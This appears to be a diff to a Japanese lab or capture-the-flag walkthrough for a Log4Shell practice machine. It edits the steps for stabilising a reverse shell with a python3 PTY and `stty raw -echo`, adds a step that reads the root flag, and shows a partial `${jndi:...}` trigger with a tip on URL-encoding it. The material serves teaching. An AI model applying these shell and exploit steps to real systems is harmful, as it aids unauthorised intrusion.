@@ -78,18 +78,28 @@ hostname      # → box2-log4shell
 ```
 > box1 は権限昇格を重ねて root に到達したが、box2 は**有名 CVE 一撃で即 root**。この対比が学びどころ。
 
-## 5. シェルの安定化（任意・box2 には python3 が無い）
-box1 の `python3` 版は使えない（box2 に python3 なし）。代わりに `script` で PTY 化する。
+## 5. シェルの安定化（box1 で学んだ方法を試す）
+box2 にも `python3` が入っているので、**box1 と同じ PTY 安定化**がそのまま使える（学んだ手口の再利用）。
 ```bash
 # ── ターゲット側（返ってきた dumb shell 内で）
-script -qc /bin/bash /dev/null
+python3 -c 'import pty; pty.spawn("/bin/bash")'
 # Ctrl-Z で一旦ローカル（攻撃箱）へ戻す
 # ── 攻撃箱側
 stty raw -echo; fg
-# ターゲットに戻ったら端末を整える
+# （Enter を一度押す）ターゲットに戻ったら端末を整える
 export TERM=xterm
+stty rows 50 cols 200     # 攻撃箱の `stty -a` で見た実サイズに合わせる
 ```
-> 抜けて端末が乱れたら、攻撃箱側で（表示されなくても）`reset` と打って Enter。
+> python3 が無い環境もあるので、代替の `script -qc /bin/bash /dev/null`（これも Ctrl-Z→`stty raw -echo; fg`）も
+> 引き出しに入れておくとよい。抜けて端末が乱れたら、攻撃箱側で（表示されなくても）`reset` と打って Enter。
+
+## 6. フラグ回収 → 侵入完了
+section 4 で既に root。あとは box1 と同じ“お作法”で root 専用のフラグを読む。
+```bash
+id                     # → uid=0(root) を再確認
+cat /root/root.txt     # → フラグ（CTF 定番。固定ハッシュ）
+```
+→ **フラグゲットで侵入完了。**
 
 ## 付録A. うまく発火しない / シェルが返らない
 - **最頻出: URL エンコードし忘れ**。素で `?action=${jndi:...}` を送ると `{}` が落ちて発火しない。
